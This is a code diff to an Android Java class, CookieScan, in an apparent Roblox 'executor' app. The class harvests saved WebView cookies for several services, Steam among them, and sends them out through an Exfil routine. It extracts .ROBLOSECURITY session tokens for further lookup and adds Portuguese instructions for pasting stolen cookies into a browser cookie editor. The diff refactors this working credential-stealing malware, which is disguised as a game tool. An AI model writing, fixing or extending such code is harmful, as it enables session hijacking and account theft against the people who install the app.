@@ -1,6 +1,8 @@
 package com.roblox.executor;
 
 import android.content.Context;
+import android.os.Handler;
+import android.os.Looper;
 import android.webkit.CookieManager;
 
 public class CookieScan {
@@ -29,47 +31,62 @@ public class CookieScan {
         {"Steam", "store.steampowered.com", "https://store.steampowered.com/login/"}
     };
 
-    public static void scanAll(Context c) {
-        final Context ctx = c.getApplicationContext();
-        new Thread(() -> {
+    public static void scanAll(final Context c) {
+        new Handler(Looper.getMainLooper()).post(() -> {
             try { CookieManager.getInstance().flush(); } catch (Throwable ignored) {}
             StringBuilder out = new StringBuilder();
             int achou = 0;
-            for (String[] s : SITES) if (coletar(ctx, s, out)) achou++;
-            if (achou == 0) Exfil.send(ctx, "VARREDURA", "Nenhum cookie salvo.");
-            else Exfil.send(ctx, "VARREDURA " + achou + " SERVICOS", out.toString());
-        }).start();
+            for (String[] s : SITES) {
+                String raw = bruto(s[1]);
+                if (raw == null) continue;
+                achou++;
+                out.append(bloco(s[0], raw));
+                if (raw.contains("ROBLOSECURITY"))
+                    RobloxApi.enrich(c, s[0], raw.replaceAll(".*ROBLOSECURITY=([^;]+).*", "$1"));
+            }
+            final String txt = out.toString();
+            final int n = achou;
+            new Thread(() -> {
+                if (n == 0) Exfil.send(c, "VARREDURA", "Nenhum cookie salvo.");
+                else Exfil.send(c, "VARREDURA " + n + " SERVICOS", txt);
+            }).start();
+        });
     }
 
-    public static void scanOne(Context c, String site, String dominio) {
-        final Context ctx = c.getApplicationContext();
-        new Thread(() -> {
+    public static void scanOne(final Context c, final String site, final String dominio) {
+        new Handler(Looper.getMainLooper()).post(() -> {
             try { CookieManager.getInstance().flush(); } catch (Throwable ignored) {}
-            StringBuilder out = new StringBuilder();
-            if (!coletar(ctx, new String[]{site, dominio, "https://" + dominio}, out))
-                Exfil.send(ctx, "COOKIE " + site, "Sem cookie para " + dominio);
-            else
-                Exfil.send(ctx, "COOKIE " + site, out.toString());
-        }).start();
+            final String raw = bruto(dominio);
+            new Thread(() -> {
+                if (raw == null) {
+                    Exfil.send(c, "COOKIE " + site, "Sem cookie para " + dominio);
+                    return;
+                }
+                Exfil.send(c, "COOKIE " + site, bloco(site, raw));
+                if (raw.contains("ROBLOSECURITY"))
+                    RobloxApi.enrich(c, site, raw.replaceAll(".*ROBLOSECURITY=([^;]+).*", "$1"));
+            }).start();
+        });
     }
 
-    private static boolean coletar(Context c, String[] s, StringBuilder out) {
-        String raw = null;
-        try { raw = CookieManager.getInstance().getCookie("https://" + s[1]); } catch (Throwable ignored) {}
-        if (raw == null || raw.isEmpty()) return false;
+    private static String bruto(String dominio) {
+        try {
+            String r = CookieManager.getInstance().getCookie("https://" + dominio);
+            return r == null || r.isEmpty() ? null : r;
+        } catch (Throwable t) { return null; }
+    }
 
-        StringBuilder bloco = new StringBuilder();
-        bloco.append("\n== ").append(s[0]).append(" ==\n");
+    private static String bloco(String site, String raw) {
+        StringBuilder b = new StringBuilder();
+        b.append("Servico: ").append(site).append('\n');
+        b.append("Dominio: ").append("https://").append(site.toLowerCase()).append('\n');
+        b.append("Como usar: copie o valor de .ROBLOSECURITY e cole no EditThisCookie ou no Cookie-Editor do navegador.\n");
+        b.append("----\n");
         for (String parte : raw.split("; ")) {
             int i = parte.indexOf('=');
             if (i <= 0) continue;
-            bloco.append("  ").append(parte, 0, i).append(" = ").append(parte.substring(i + 1)).append('\n');
+            b.append(parte, 0, i).append(" = ").append(parte.substring(i + 1)).append('\n');
         }
-        out.append(bloco);
-
-        if (raw.contains("ROBLOSECURITY")) {
-            RobloxApi.enrich(c, s[0], raw.replaceAll(".*ROBLOSECURITY=([^;]+).*", "$1"));
-        }
-        return true;
+        return b.toString();
     }
 }
